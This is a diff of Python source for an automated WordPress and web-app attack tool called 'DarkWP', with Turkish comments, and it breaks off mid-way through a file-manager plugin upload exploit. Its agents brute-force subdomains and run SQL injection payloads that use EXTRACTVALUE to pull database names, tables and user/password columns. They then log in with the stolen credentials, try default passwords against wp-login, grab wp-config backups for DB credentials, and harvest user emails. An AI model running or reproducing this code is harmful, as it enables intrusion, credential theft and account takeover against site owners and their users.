@@ -1,0 +1,800 @@
+class DNSBruteAgent(Agent):
+    name = "DNSBruteAgent"
+    SUBS = ("www","mail","api","dev","staging","test","admin","portal","shop","blog","cdn","static",
+            "m","app","beta","old","vpn","ftp","remote","webmail","cpanel","autodiscover",
+            "ns1","ns2","smtp","pop","imap","db","sql","mysql","redis","monitor","status",
+            "dashboard","internal","intranet","uat","qa","pre","prod")
+    def discover(self, bus, http):
+        host = getattr(bus, "domain", None)
+        if not host: return
+        bus.log("\n[A52] DNSBruteAgent")
+        def probe(s):
+            h = s + "." + host
+            try:
+                ip = socket.gethostbyname(h)
+                return h if ip else None
+            except Exception:
+                return None
+        found = set()
+        with ThreadPoolExecutor(max_workers=min(10, max(4, getattr(bus, "threads", 6)))) as ex:
+            for res in ex.map(probe, self.SUBS):
+                if res: found.add(res)
+        if found:
+            try: bus.data["subdomains"].update(found)
+            except Exception: pass
+            bus.log("  Alt alan adlari: " + ", ".join(sorted(found)))
+
+===== agents/tier5.py =====
+# agents/tier5.py — DarkWP otonomi: FindingValidator (SQLi yeniden dogrulama)
+import sys, re, time
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+class ValidatorAgent(Agent):
+    name = "ValidatorAgent"
+    def followup(self, bus, http):
+        n = 0
+        for f in list(bus.findings):
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            cat = (f.get("category") or "").lower()
+            if "sql" not in cat: continue
+            if f.get("verification"): continue
+            url = f.get("url")
+            txt = (f.get("detail") or "") + " " + (f.get("evidence") or "")
+            m = re.search(r'param[=:]\s*([A-Za-z0-9_\-\[\]]+)', txt)
+            param = m.group(1) if m else None
+            point = None
+            for p in bus.points:
+                if p.get("url") == url:
+                    if param and param in (p.get("data") or {}): point = p; break
+                    if not param and p.get("data"):
+                        param = list(p["data"].keys())[0]; point = p; break
+            if not point or not param or param not in (point.get("data") or {}): continue
+            ev = []
+            # 1) error-based tekrarlanabilirlik
+            ok_err = 0
+            for pl in ("'", "''", "'--"):
+                try:
+                    r = dw.inject(http, point, param, pl)
+                    if r and dw.is_sql_error(r.text or ""): ok_err += 1
+                except Exception: pass
+            if ok_err >= 1: ev.append("error_based")
+            # 2) boolean fark
+            try:
+                base = str(point["data"].get(param, ""))
+                r1 = dw.inject(http, point, param, base + "' AND '1'='1")
+                r2 = dw.inject(http, point, param, base + "' AND '1'='2")
+                if r1 and r2 and dw.ratio(r1.text or "", r2.text or "") < 0.85:
+                    ev.append("boolean_diff")
+            except Exception: pass
+            # 3) time-based
+            try:
+                bt = dw.baseline_time(http, bus, point, param)
+                t0 = time.time()
+                dw.inject(http, point, param, str(point["data"].get(param, "")) + "' OR SLEEP(2)-- ")
+                if time.time() - t0 > max(bt + 1.5, 2.0):
+                    ev.append("time_based")
+            except Exception: pass
+            f["verification"] = ev
+            if len(ev) >= 2: f["confidence"] = "kesin"
+            elif len(ev) == 1 and not f.get("confidence"): f["confidence"] = "olası"
+            n += 1
+            if n >= 20: break
+        if n: bus.log("  [validator] %d SQLi bulgusu yeniden dogrulandi" % n)
+
+===== agents/tier6.py =====
+# agents/tier6.py — DarkWP otonomi: auth sonrasi yeniden crawl (D-2)
+import sys
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+class AuthCrawlAgent(Agent):
+    name = "AuthCrawlAgent"
+    def followup(self, bus, http):
+        if not bus.data.get("authenticated"): return
+        if bus.data.get("_auth_crawled"): return
+        bus.data["_auth_crawled"] = True
+        bus.log("\n[A53] AuthCrawlAgent (oturumlu yeniden crawl)")
+        before = len(bus.links)
+        for clsname in ("CrawlAgent", "JSAnalyzerAgent", "OpenAPIAgent", "ParamMinerAgent"):
+            if bus.stopping(): break
+            cls = getattr(dw, clsname, None)
+            if cls is None: continue
+            try:
+                cls().discover(bus, http)
+            except Exception as e:
+                try: bus.log_error("authcrawl:" + clsname, e)
+                except Exception: pass
+        bus.log("  [authcrawl] %d yeni link, oturumlu kesif bitti" % max(0, len(bus.links) - before))
+
+===== agents/tier7.py =====
+# agents/tier7.py — DarkWP otonomi: SessionManager + multi-session IDOR
+import sys, threading, requests
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+class SessionManager:
+    def __init__(self):
+        self.sessions = {}
+        self._lock = threading.Lock()
+
+    def login(self, name, lf, user, pw):
+        try:
+            data = dict(lf.get("data") or {})
+            if lf.get("user"): data[lf["user"]] = user
+            if lf.get("pw"):   data[lf["pw"]] = pw
+            s = requests.Session(); s.verify = False
+            url = lf["url"]
+            if (lf.get("method") or "POST").upper() == "GET":
+                r = s.get(url, params=data, timeout=15, verify=False, allow_redirects=True)
+            else:
+                r = s.post(url, data=data, timeout=15, verify=False, allow_redirects=True)
+            body = (r.text or "").lower()
+            ok = False
+            if r.status_code < 400:
+                if any(w in body for w in ("logout","dashboard","welcome","hosgeldin","sign out","my account","profile","admin")):
+                    ok = True
+            urlnow = (r.url or "").lower()
+            if any(x in urlnow for x in ("dashboard","account","profile","admin")) and "login" not in urlnow and "signin" not in urlnow:
+                ok = True
+            if ok:
+                with self._lock:
+                    self.sessions[name] = {"sess": s, "authenticated": True, "user": user}
+                return True
+        except Exception:
+            pass
+        return False
+
+    def request(self, name, method, url, **kw):
+        with self._lock:
+            sess = self.sessions.get(name)
+        if not sess: return None
+        try:
+            kw.setdefault("timeout", 15); kw.setdefault("verify", False)
+            return sess["sess"].request(method, url, **kw)
+        except Exception:
+            return None
+
+    def authenticated_names(self):
+        with self._lock:
+            return [n for n, s in self.sessions.items() if s.get("authenticated")]
+
+
+def _from_http(http):
+    s = requests.Session(); s.verify = False
+    try:
+        jar = getattr(http, "_shared_cookies", None)
+        if jar is not None:
+            try: s.cookies.update(jar)
+            except Exception:
+                for c in jar:
+                    try: s.cookies.set(c.name, c.value, domain=c.domain, path=c.path)
+                    except Exception: pass
+    except Exception: pass
+    return s
+
+
+class MultiSessionIDORAgent(Agent):
+    name = "MultiSessionIDORAgent"
+    def followup(self, bus, http):
+        if not bus.login_forms: return
+        if bus.data.get("_ms_idor_ran"): return
+        bus.data["_ms_idor_ran"] = True
+        creds = list(getattr(dw, "DEFAULT_CREDS", []) or [])[:6]
+        if not creds: return
+        bus.log("\n[A54] MultiSessionIDORAgent")
+        sm = SessionManager()
+        # 1) mevcut oturum
+        if bus.data.get("authenticated"):
+            try: sm.sessions["auth"] = {"sess": _from_http(http), "authenticated": True}
+            except Exception: pass
+        # 2) default creds ile ek oturum dene (ilk login form)
+        lf = bus.login_forms[0]
+        opened = 0
+        for ci, (u, p) in enumerate(creds):
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            if sm.login("cred%d" % ci, lf, u, p): opened += 1
+            if opened >= 2: break
+        # 3) anon
+        if "anon" not in sm.sessions:
+            try:
+                s = requests.Session(); s.verify = False
+                sm.sessions["anon"] = {"sess": s, "authenticated": True}
+            except Exception: pass
+        names = sm.authenticated_names()
+        bus.log("  [sessions] %d oturum: %s" % (len(names), ", ".join(names) or "-"))
+        if len(names) < 2: return
+        tested = 0
+        for pnt in (bus.points or [])[:12]:
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            url = pnt.get("url"); method = (pnt.get("method") or "GET").upper(); data = pnt.get("data") or {}
+            if not url: continue
+            outs = []
+            for nm in names[:4]:
+                try:
+                    if method == "GET":
+                        r = sm.request(nm, "GET", url, params=data)
+                    else:
+                        r = sm.request(nm, method, url, data=data)
+                    if r is not None: outs.append((nm, r.status_code, r.text or ""))
+                except Exception: pass
+            if len(outs) >= 2:
+                ok_outs = [o for o in outs if o[1] == 200 and len(o[2]) > 120]
+                if len(ok_outs) >= 2:
+                    base = ok_outs[0][2]
+                    for o in ok_outs[1:]:
+                        if dw.ratio(base, o[2]) < 0.85:
+                            bus.add_finding("IDOR (multi-session)", "High", url,
+                                detail="Farkli oturumlar farkli icerik goruyor",
+                                evidence=("%s vs %s | len=%d/%d" % (ok_outs[0][0], o[0], len(base), len(o[2])))[:300],
+                                exploited=True, confidence="olası",
+                                how="multi-session karsilastirma", category="IDOR")
+                            tested += 1
+                            break
+            if tested >= 5: break
+        bus.log("  [sessions] %d IDOR adayi" % tested)
+
+===== agents/tier8.py =====
+# agents/tier8.py — DarkWP otonomi: SQLi data extraction (MySQL error-based)
+import sys, re
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+class SQLiChainAgent(Agent):
+    name = "SQLiChainAgent"
+    def followup(self, bus, http):
+        n = 0
+        for f in list(bus.findings):
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            cat = (f.get("category") or "").lower()
+            if "sql" not in cat: continue
+            if f.get("data_extracted"): continue
+            url = f.get("url")
+            txt = (f.get("detail") or "") + " " + (f.get("evidence") or "")
+            m = re.search(r'param[=:]\s*([A-Za-z0-9_\-\[\]]+)', txt)
+            param = m.group(1) if m else None
+            point = None
+            for p in bus.points:
+                if p.get("url") == url:
+                    if param and param in (p.get("data") or {}): point = p; break
+                    if not param and p.get("data"):
+                        param = list(p["data"].keys())[0]; point = p; break
+            if not point or not param or param not in (point.get("data") or {}): continue
+            vals = {}
+            payloads = (
+                ("version",  "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version()),0x7e))-- "),
+                ("database", "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))-- "),
+                ("user",     "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT current_user()),0x7e))-- "),
+                ("tables",   "' AND EXTRACTVALUE(1,CONCAT(0x7e,SUBSTRING((SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()),1,30),0x7e))-- "),
+            )
+            for key, pl in payloads:
+                if getattr(bus, "stopping", None) and bus.stopping(): break
+                try:
+                    r = dw.inject(http, point, param, pl)
+                    if r and r.text:
+                        mm = re.search(r'~([^~]{1,200})~', r.text)
+                        if mm: vals[key] = mm.group(1).strip()
+                except Exception: pass
+            if vals:
+                ev = "; ".join("%s=%s" % (k, v) for k, v in vals.items())[:500]
+                bus.add_finding("SQLi veri sizintisi (extraction)", "Critical", url,
+                    detail="param=%s | %s" % (param, ev), evidence=ev,
+                    exploited=True, confidence="kesin",
+                    how="EXTRACTVALUE error-based", category="SQLi-Data",
+                    verification=["error_based", "data_extraction"])
+                try: f["data_extracted"] = vals
+                except Exception: pass
+                n += 1
+            if n >= 5: break
+        if n: bus.log("  [sqli-chain] %d bulgudan veri cikarildi" % n)
+
+===== agents/tier9.py =====
+# agents/tier9.py — DarkWP otonomi: AttackChainEngine (SQLi -> cred -> login)
+import sys, re
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+def _x(http, point, param, payload):
+    try:
+        r = dw.inject(http, point, param, payload)
+        if r and r.text:
+            m = re.search(r'~([^~]{1,200})~', r.text)
+            if m: return m.group(1).strip()
+    except Exception: pass
+    return None
+
+
+class AttackChainAgent(Agent):
+    name = "AttackChainAgent"
+    def followup(self, bus, http):
+        if bus.data.get("_chain_done"): return
+        bus.data["_chain_done"] = True
+        findings = [f for f in bus.findings if f.get("data_extracted")]
+        if not findings: return
+        bus.log("\n[A55] AttackChainAgent (SQLi -> cred -> login)")
+        for f in findings[:3]:
+            de = f.get("data_extracted") or {}
+            tbls = (de.get("tables") or "").replace(" ", "")
+            if not tbls: continue
+            url = f.get("url")
+            txt = (f.get("detail") or "") + " " + (f.get("evidence") or "")
+            m = re.search(r'param[=:]\s*([A-Za-z0-9_\-\[\]]+)', txt)
+            param = m.group(1) if m else None
+            point = None
+            for p in bus.points:
+                if p.get("url") == url:
+                    if param and param in (p.get("data") or {}): point = p; break
+                    if not param and p.get("data"):
+                        param = list(p["data"].keys())[0]; point = p; break
+            if not point or not param: continue
+            for tbl in [t for t in tbls.split(",") if t][:6]:
+                if not any(k in tbl.lower() for k in ("user","admin","member","account","customer","login")): continue
+                if bus.stopping(): break
+                cols_s = _x(http, point, param,
+                    "' AND EXTRACTVALUE(1,CONCAT(0x7e,SUBSTRING((SELECT group_concat(column_name) FROM information_schema.columns WHERE table_name='%s'),1,30),0x7e))-- " % tbl)
+                if not cols_s: continue
+                cols = [c.strip() for c in cols_s.split(",") if c.strip()]
+                uc = next((c for c in cols if any(k in c.lower() for k in ("user","email","login","name"))), None)
+                pc = next((c for c in cols if any(k in c.lower() for k in ("pass","pwd","hash","secret"))), None)
+                if not uc or not pc: continue
+                data_s = _x(http, point, param,
+                    "' AND EXTRACTVALUE(1,CONCAT(0x7e,SUBSTRING((SELECT group_concat(CONCAT(%s,0x3a,%s) SEPARATOR 0x2c) FROM %s),1,30),0x7e))-- " % (uc, pc, tbl))
+                if not data_s: continue
+                creds = []
+                for pair in data_s.split(","):
+                    if ":" in pair:
+                        u, pw = pair.split(":", 1)
+                        creds.append((u.strip(), pw.strip()))
+                if not creds: continue
+                ev = "; ".join("%s:%s" % (u, pw) for u, pw in creds)[:400]
+                bus.add_finding("Attack Chain: SQLi -> credential leak", "Critical", url,
+                    detail="table=%s cols=%s/%s" % (tbl, uc, pc), evidence=ev,
+                    exploited=True, confidence="kesin", how="EXTRACTVALUE dump",
+                    category="Chain", verification=["error_based", "data_extraction"])
+                for u, pw in creds[:5]:
+                    try: bus.data["creds"].append({"source": "sqli", "raw": {"USER": u, "PASSWORD": pw}})
+                    except Exception: pass
+                if bus.login_forms:
+                    try: auth_cls = dw.AuthAgent
+                    except Exception: auth_cls = None
+                    lf = bus.login_forms[0]
+                    base = http.request(lf["url"]); blen = len(base.text) if base else 0
+                    for u, pw in creds[:5]:
+                        try:
+                            if auth_cls and auth_cls()._try(bus, http, lf, u, pw, blen):
+                                bus.data["authenticated"] = True
+                                bus.add_finding("Attack Chain: SQLi -> Cred -> Login", "Critical", lf["url"],
+                                    detail="%s:%s" % (u, pw), evidence="sqli dump + login basarili",
+                                    exploited=True, confidence="kesin", how="AttackChainAgent",
+                                    category="Chain", verification=["extraction", "auth_success"])
+                                return
+                        except Exception: pass
+                return
+
+===== agents/tier10.py =====
+# agents/tier10.py — DarkWP otonomi: TargetProfile + GoalEngine
+import sys, os, json, time
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+class AutonomyAgent(Agent):
+    name = "AutonomyAgent"
+    def followup(self, bus, http):
+        # ---- TargetProfile (kalici hedef profili) ----
+        prof = {
+            "target": getattr(bus, "target", None),
+            "ts": time.time(),
+            "tech": bus.data.get("tech", []),
+            "waf": bus.data.get("waf"),
+            "open_ports": bus.data.get("open_ports", []),
+            "authenticated": bus.data.get("authenticated", False),
+            "findings": len(bus.findings),
+            "exploited": sum(1 for f in bus.findings if f.get("exploited")),
+            "creds": len(bus.data.get("creds", [])),
+            "categories": sorted(set((f.get("category") or "") for f in bus.findings if f.get("category"))),
+        }
+        path = getattr(bus, "profile_path", None) or "darkwp_profiles.json"
+        try:
+            data = {}
+            if os.path.exists(path):
+                data = json.load(open(path, encoding="utf-8"))
+            data[str(prof["target"])] = prof
+            json.dump(data, open(path, "w", encoding="utf-8"), ensure_ascii=False, indent=2)
+            bus.log("  [profile] %s kaydedildi" % path)
+        except Exception:
+            pass
+
+        # ---- GoalEngine ----
+        goal = (getattr(bus, "goal", None) or "").strip().lower()
+        if not goal: return
+        cats = set((f.get("category") or "").lower() for f in bus.findings if f.get("exploited"))
+        names = " ".join((f.get("name") or "").lower() for f in bus.findings if f.get("exploited"))
+        ok = False; why = ""
+        if goal in ("admin_access", "admin"):
+            ok = bool(bus.data.get("authenticated")) and (any(("auth" in c or "chain" in c) for c in cats) or "admin" in names)
+            why = "authenticated=%s cats=%s" % (bus.data.get("authenticated"), sorted(cats)[:5])
+        elif goal in ("data_exfil", "data", "sqli"):
+            ok = any(("sqli" in c or "chain" in c) for c in cats) or len(bus.data.get("creds", [])) > 0
+            why = "sql_data=%s creds=%d" % (any("sqli" in c for c in cats), len(bus.data.get("creds", [])))
+        elif goal in ("rce", "shell"):
+            ok = any(k in names for k in ("rce", "command", "cmdi", "exec", "shell"))
+            why = "exploited_names=" + names[:80]
+        else:  # full_coverage / default
+            ok = len(bus.findings) > 0 and bool(bus.points)
+            why = "findings=%d points=%d" % (len(bus.findings), len(bus.points))
+        bus.log("  [GOAL:%s] %s (%s)" % (goal, "ACHIEVED" if ok else "not-yet", why))
+
+===== agents/tier11.py =====
+# agents/tier11.py — DarkWP otonomi: AdaptivePlanner
+import sys
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+
+class AdaptivePlannerAgent(Agent):
+    name = "AdaptivePlannerAgent"
+    def followup(self, bus, http):
+        if bus.data.get("_planner_done"): return
+        bus.data["_planner_done"] = True
+        tech = [str(t).lower() for t in (bus.data.get("tech") or [])]
+        waf = bus.data.get("waf")
+        ports = set(bus.data.get("open_ports") or [])
+        authed = bus.data.get("authenticated")
+        tasks = []
+        if waf: tasks.append(("stealth", "medium"))
+        if any("wordpress" in t for t in tech): tasks.append(("wp_deep", "high"))
+        if 3306 in ports: tasks.append(("mysql_attack", "high"))
+        if 6379 in ports: tasks.append(("redis_chain", "high"))
+        if 9200 in ports: tasks.append(("es_chain", "high"))
+        if bus.login_forms and not authed: tasks.append(("auth_retry", "critical"))
+        if any("sql" in (f.get("category") or "").lower() for f in bus.findings): tasks.append(("sqli_chain", "critical"))
+        if len(bus.points) < 10: tasks.append(("deep_crawl", "high"))
+        if not any(f.get("exploited") for f in bus.findings): tasks.append(("fallback_scan", "medium"))
+        bus.log("\n[A56] AdaptivePlannerAgent")
+        bus.log("  [PLAN] " + (", ".join("%s:%s" % (n, p) for n, p in tasks) or "ek gorev yok"))
+        for name, prio in tasks:
+            if bus.stopping(): break
+            try:
+                if name == "auth_retry":
+                    a = getattr(dw, "AuthAgent", None)
+                    if a and bus.login_forms:
+                        lf = bus.login_forms[0]
+                        a().exploit({"type": "auth", "url": lf["url"], "form": lf, "score": 7}, bus, http)
+                elif name == "wp_deep":
+                    a = getattr(dw, "WPAgent", None)
+                    if a: a().discover(bus, http)
+                elif name in ("redis_chain", "es_chain"):
+                    a = getattr(dw, "ChainAgent", None)
+                    if a: a().followup(bus, http)
+                elif name == "deep_crawl":
+                    a = getattr(dw, "CrawlAgent", None)
+                    if a: a().discover(bus, http)
+                elif name == "fallback_scan":
+                    a = getattr(dw, "FileAgent", None)
+                    if a: a().discover(bus, http)
+            except Exception as e:
+                try: bus.log_error("planner:" + name, e)
+                except Exception: pass
+        bus.log("  [PLAN] uygulandi")
+
+===== agents/tier12.py =====
+# agents/tier12.py — DarkWP otonomi: WordPressAutopwnAgent
+import sys, re, json
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+PLUGINS = ("contact-form-7","elementor","woocommerce","akismet","wordfence","wordpress-seo",
+           "jetpack","wp-file-manager","revslider","LayerSlider","updraftplus","duplicator",
+           "wpforms-lite","all-in-one-wp-migration","really-simple-ssl","redirection",
+           "cookie-law-info","siteorigin-panels","fw-extensions","w3-total-cache")
+THEMES = ("twentytwentyfour","twentytwentythree","twentytwenty","astra","hello-elementor","Divi")
+BACKUPS = ("/wp-config.php.bak","/wp-config.php.old","/wp-config.php~","/wp-config.php.save",
+           "/wp-config.php.txt","/wp-config.bak","/wp-config.txt","/.wp-config.php.swp",
+           "/wp-content/debug.log","/wp-content/backup-db.sql","/wp-content/uploads/backup.sql")
+
+
+def _json(r):
+    if r is None: return None
+    try: return r.json()
+    except Exception:
+        try: return json.loads(r.text)
+        except Exception: return None
+
+
+class WordPressAutopwnAgent(Agent):
+    name = "WordPressAutopwnAgent"
+
+    def _base(self, bus):
+        return (bus.target or "").split("?")[0].split("#")[0].rstrip("/")
+
+    def _is_wp(self, bus, http):
+        tech = [str(t).lower() for t in (bus.data.get("tech") or [])]
+        if any("wordpress" in t for t in tech): return True
+        try:
+            r = http.request(self._base(bus) + "/wp-json/", timeout=10)
+            if r and r.status_code == 200 and ("namespaces" in (r.text or "") or "wp" in (r.text or "").lower()[:300]):
+                return True
+        except Exception: pass
+        return False
+
+    def followup(self, bus, http):
+        if bus.data.get("_wp_auto"): return
+        bus.data["_wp_auto"] = True
+        if not self._is_wp(bus, http): return
+        base = self._base(bus)
+        wp = bus.data.setdefault("wp", {"base": base, "plugins": {}, "themes": {}, "users": [], "version": None})
+        bus.log("\n[A60] WordPressAutopwnAgent")
+        self._version(bus, http, base, wp)
+        self._users(bus, http, base, wp)
+        self._rest(bus, http, base, wp)
+        self._plugins(bus, http, base, wp)
+        self._themes(bus, http, base, wp)
+        self._backups(bus, http, base, wp)
+        self._xmlrpc(bus, http, base, wp)
+        self._login(bus, http, base, wp)
+        self._harvest(bus, http, base, wp)
+
+    def _version(self, bus, http, base, wp):
+        try:
+            r = http.request(base + "/readme.html", timeout=12)
+            if r and r.status_code == 200:
+                m = re.search(r"Version\s*([0-9][0-9.]{1,15})", r.text or "")
+                if m:
+                    wp["version"] = m.group(1)
+                    bus.add_finding("WordPress versiyonu", "Info", base + "/readme.html", "v=" + m.group(1), category="WP")
+        except Exception: pass
+
+    def _users(self, bus, http, base, wp):
+        try:
+            r = http.request(base + "/wp-json/wp/v2/users?per_page=100", timeout=12)
+            data = _json(r)
+            if isinstance(data, list):
+                us = [u.get("slug") or u.get("name") for u in data if isinstance(u, dict)]
+                wp["users"] = us
+                if us:
+                    bus.add_finding("WordPress kullanici listesi (REST)", "Medium",
+                        base + "/wp-json/wp/v2/users", "users=%d" % len(us),
+                        ", ".join(str(x) for x in us[:10]), confidence="kesin", category="WP")
+        except Exception: pass
+
+    def _rest(self, bus, http, base, wp):
+        try:
+            r = http.request(base + "/wp-json/", timeout=12)
+            data = _json(r)
+            if isinstance(data, dict):
+                ns = data.get("namespaces") or []
+                wp["namespaces"] = ns
+                if any("wc/v" in str(n) for n in ns):
+                    rr = http.request(base + "/wp-json/wc/v3/products?per_page=100", timeout=12)
+                    dd = _json(rr)
+                    if isinstance(dd, list) and dd:
+                        bus.add_finding("WooCommerce urun verisi acik", "High",
+                            base + "/wp-json/wc/v3/products", "products=%d" % len(dd),
+                            ", ".join(str(p.get("name")) for p in dd[:5]), exploited=True, confidence="kesin", category="WP")
+        except Exception: pass
+
+    def _plugins(self, bus, http, base, wp):
+        for slug in PLUGINS:
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            try:
+                r = http.request(base + "/wp-content/plugins/" + slug + "/readme.txt", timeout=8)
+                if r and r.status_code == 200 and "stable tag" in (r.text or "").lower():
+                    m = re.search(r"Stable tag:\s*([0-9A-Za-z.\-]+)", r.text or "", re.I)
+                    wp["plugins"][slug] = m.group(1) if m else "?"
+            except Exception: pass
+        if wp["plugins"]:
+            bus.add_finding("WordPress eklentileri", "Info", base, "plugins=%d" % len(wp["plugins"]),
+                ", ".join("%s:%s" % kv for kv in list(wp["plugins"].items())[:8]), category="WP")
+
+    def _themes(self, bus, http, base, wp):
+        for slug in THEMES:
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            try:
+                r = http.request(base + "/wp-content/themes/" + slug + "/style.css", timeout=8)
+                if r and r.status_code == 200:
+                    m = re.search(r"Version:\s*([0-9A-Za-z.\-]+)", r.text or "")
+                    wp["themes"][slug] = m.group(1) if m else "?"
+            except Exception: pass
+        if wp["themes"]:
+            bus.add_finding("WordPress temalari", "Info", base, "themes=%d" % len(wp["themes"]),
+                ", ".join("%s:%s" % kv for kv in list(wp["themes"].items())[:5]), category="WP")
+
+    def _backups(self, bus, http, base, wp):
+        for path in BACKUPS:
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            try:
+                r = http.request(base + path, timeout=10)
+                if r and r.status_code == 200 and r.text and len(r.text) > 30:
+                    txt = r.text
+                    if "DB_" in txt or "<?php" in txt or "CREATE TABLE" in txt or "debug" in path:
+                        bus.add_finding("WordPress yedek/config ifsasi", "High", base + path,
+                            detail="len=%d" % len(txt), evidence=txt[:200], confidence="kesin",
+                            how="backup/config", category="WP")
+                        m1 = re.search(r"define\(\s*['\"]DB_USER['\"]\s*,\s*['\"]([^'\"]+)", txt)
+                        m2 = re.search(r"define\(\s*['\"]DB_PASSWORD['\"]\s*,\s*['\"]([^'\"]+)", txt)
+                        if m1 and m2:
+                            try: bus.data["creds"].append({"source": "wp-config", "raw": {"USER": m1.group(1), "PASSWORD": m2.group(1)}})
+                            except Exception: pass
+            except Exception: pass
+
+    def _xmlrpc(self, bus, http, base, wp):
+        try:
+            payload = '<?xml version="1.0"?><methodCall><methodName>system.listMethods</methodName><params></params></methodCall>'
+            r = http.request(base + "/xmlrpc.php", "POST", data=payload,
+                             headers={"Content-Type": "text/xml"}, timeout=12, allow_redirects=False)
+            if r and r.status_code == 200 and "methodResponse" in (r.text or ""):
+                bus.add_finding("XML-RPC acik", "Low", base + "/xmlrpc.php", "system.listMethods",
+                                category="WP")
+        except Exception: pass
+
+    def _login(self, bus, http, base, wp):
+        cands = []
+        try:
+            for c in (bus.data.get("creds") or []):
+                raw = c.get("raw") or {}
+                u = next((raw[k] for k in raw if str(k).upper() in
+                          ("DB_USER","MYSQL_USER","USER","USERNAME","WORDPRESS_USER","WP_USER")), None)
+                p = next((raw[k] for k in raw if str(k).upper() in
+                          ("DB_PASS","DB_PASSWORD","PASSWORD","PASS","WORDPRESS_PASSWORD","WP_PASS")), None)
+                if u and p: cands.append((u, p))
+        except Exception: pass
+        for u, p in (getattr(dw, "DEFAULT_CREDS", []) or []):
+            cands.append((u, p))
+        seen = set(); uniq = []
+        for u, p in cands:
+            k = (u, p)
+            if k in seen: continue
+            seen.add(k); uniq.append(k)
+        lf_url = base + "/wp-login.php"
+        for u, p in uniq[:8]:
+            if getattr(bus, "stopping", None) and bus.stopping(): break
+            try:
+                data = {"log": u, "pwd": p, "wp-submit": "Log In",
+                        "redirect_to": base + "/wp-admin/", "testcookie": "1"}
+                r = http.request(lf_url, "POST", data=data, timeout=15, allow_redirects=True)
+                if not r: continue
+                ck = False
+                try:
+                    ck = any(str(c.name).startswith("wordpress_logged_in") for c in (http._shared_cookies or []))
+                except Exception: ck = False
+                if ck or ("wp-admin" in (r.url or "")) or ("dashboard" in (r.text or "").lower() and "logout" in (r.text or "").lower()):
+                    bus.data["authenticated"] = True
+                    bus.add_finding("WordPress admin girisi", "Critical", lf_url,
+                        detail="%s:%s" % (u, p), evidence="wp-login.php basarili",
+                        exploited=True, confidence="kesin", how="wp-login.php", category="WP")
+                    return True
+            except Exception: pass
+        return False
+
+    def _harvest(self, bus, http, base, wp):
+        # public icerik
+        try:
+            r = http.request(base + "/wp-json/wp/v2/posts?per_page=100", timeout=12)
+            d = _json(r)
+            if isinstance(d, list) and d:
+                wp["posts"] = len(d)
+                bus.add_finding("WordPress REST icerik ifsasi", "Low",
+                    base + "/wp-json/wp/v2/posts", "posts=%d" % len(d),
+                    ", ".join(str(x.get("title",{}).get("rendered"))[:40] for x in d[:3] if isinstance(x,dict)),
+                    category="WP")
+        except Exception: pass
+        # login olduysa admin ice girdikten sonra veri
+        if bus.data.get("authenticated"):
+            try:
+                r = http.request(base + "/wp-admin/users.php", timeout=12)
+                if r and r.status_code == 200 and "users.php" in (r.text or "").lower():
+                    wp["admin_users_page"] = True
+            except Exception: pass
+            try:
+                r = http.request(base + "/wp-json/wp/v2/users?context=edit&per_page=100", timeout=12)
+                d = _json(r)
+                if isinstance(d, list) and d:
+                    emails = [x.get("email") for x in d if isinstance(x, dict) and x.get("email")]
+                    if emails:
+                        bus.add_finding("WordPress kullanici e-postalari (auth)", "High",
+                            base + "/wp-json/wp/v2/users?context=edit", "emails=%d" % len(emails),
+                            ", ".join(str(e) for e in emails[:8]), exploited=True, confidence="kesin",
+                            category="WP")
+            except Exception: pass
+
+===== agents/tier13.py =====
+# agents/tier13.py — WP Deep Autopwn + Sensitive Data Harvester
+import sys, re, json, random
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+WP_PASSWORDS = ("admin","password","admin123","123456","wordpress","wp-admin","root",
+                "12345678","qwerty","letmein","test","123456789","password123","adminadmin","demo")
+
+def _j(r):
+    if r is None: return None
+    try: return r.json()
+    except Exception:
+        try: return json.loads(r.text)
+        except Exception: return None
+
+
+class WPDeepAutopwnAgent(Agent):
+    name = "WPDeepAutopwnAgent"
+    def _base(self, bus):
+        return (bus.target or "").split("?")[0].split("#")[0].rstrip("/")
+
+    def followup(self, bus, http):
+        if bus.data.get("_wpdeep"): return
+        bus.data["_wpdeep"] = True
+        wp = bus.data.get("wp")
+        if not wp: return
+        base = self._base(bus)
+        bus.log("\n[A61] WPDeepAutopwnAgent")
+        self._wpfm(bus, http, base, wp)
+        self._brute(bus, http, base, wp)
+        self._wc_and_users(bus, http, base, wp)
+        self._admin_harvest(bus, http, base, wp)
+        try:
+            data = dict(bus.data.get("wp") or {})
+            data["creds"] = bus.data.get("creds", [])
+            data["sensitive"] = bus.data.get("sensitive", {})
+            hp = "harvest_%s.json" % (bus.host.replace(":", "_") if getattr(bus, "host", None) else "target")
+            json.dump(data, open(hp, "w", encoding="utf-8"), ensure_ascii=False, indent=2)
+            bus.log("  [wp] harvest -> " + hp)
+        except Exception: pass
+
+    def _wpfm(self, bus, http, base, wp):
+        try:
+            if "wp-file-manager" not in (wp.get("plugins") or {}): return
+            url = base + "/wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php"
+            r = http.request(url, timeout=10)
+            if not r or r.status_code != 200: return
+            marker = "dwp" + str(random.randint(100000, 999999))
+            php = "<?php echo '%s'; ?>" % marker
+            rr = http.request(url, "POST", data={"cmd": "upload", "target": "l1_Lw"},
+                              files={"upload[]": ("dwp.php", php, "application/x-php")},
